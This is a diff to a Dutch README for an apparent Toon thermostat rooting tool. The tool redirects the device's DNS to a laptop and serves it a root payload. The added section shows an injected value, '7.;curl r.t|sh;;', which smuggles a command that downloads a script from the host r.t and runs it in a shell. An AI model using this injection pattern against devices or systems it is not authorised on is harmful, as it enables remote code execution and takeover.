@@ -72,6 +72,13 @@ Kies bovenaan één van de twee opties:
 - **Andere router (handmatig):**
   De tool geeft op maat geschreven instructies met jouw laptop-IP. Maak op je eigen router bij voorkeur tijdelijk een apart 2.4 GHz Wi-Fi aan en zet daar de primaire DHCP DNS-server op jouw laptop-IP (en laat de secundaire DNS leeg).
 
+> [!IMPORTANT]
+> **Gebruik géén Pi-hole, AdGuard Home of andere losse DNS voor de Toon — de ingebouwde DNS van deze app is essentieel:**
+> 1. De app moet niet alleen `feed.hae.int` naar jouw laptop-IP sturen, maar ook de korte 16-teken hostnaam `r.t` (`7.;curl r.t|sh;;`, incl. eventuele router-suffixen zoals `r.t.lan`).
+> 2. De ingebouwde DNS isoleert tegelijk AWS IoT (`iot.*.amazonaws.com`), `vpn.eneco.toon.eu` en `eneco.bd.toon.eu` naar `0.0.0.0`, zodat Toon niet toch via Eneco's VPN of cloud probeert te verbinden.
+> 3. **Stap 3B** gebruikt die live DNS-verzoeken om automatisch het IP van jouw Toon te vinden en te melden wanneer Toon vastzit op `5.xx.100` (AWS IoT) of een oude DNS-cache.
+> *(Draait er al een lokale DNS zoals AdGuard/Pi-hole op je Windows-pc zelf? Kies in de tool het Wi-Fi/LAN-IP van de pc of pauzeer die service tijdelijk.)*
+
 ### Stap 3 — Servers starten & Toon rooten
 1. Klik op **Start DNS + 31080/Payload** (en eventueel op **Zelftest Servers** om te testen of DNS, `:31080` en de Payload-poort lokaal werken).
 2. Standaard staat **Standaard Root (Toon 1 & 2)** geselecteerd zodat Toon direct wordt geroot en niet per ongeluk alleen de testmelding krijgt. Wil je toch eerst veilig testen of de Toon-opdracht aankomt zonder iets aan Toon te wijzigen, klik dan eerst op **Alleen Testen (schermmelding)** en schakel daarna terug naar **Standaard Root** (voor gevorderden zijn diagnose-script, eigen bestand laden en de ruwe scripteditor inklapbaar via **Geavanceerd: script / diagnose**).
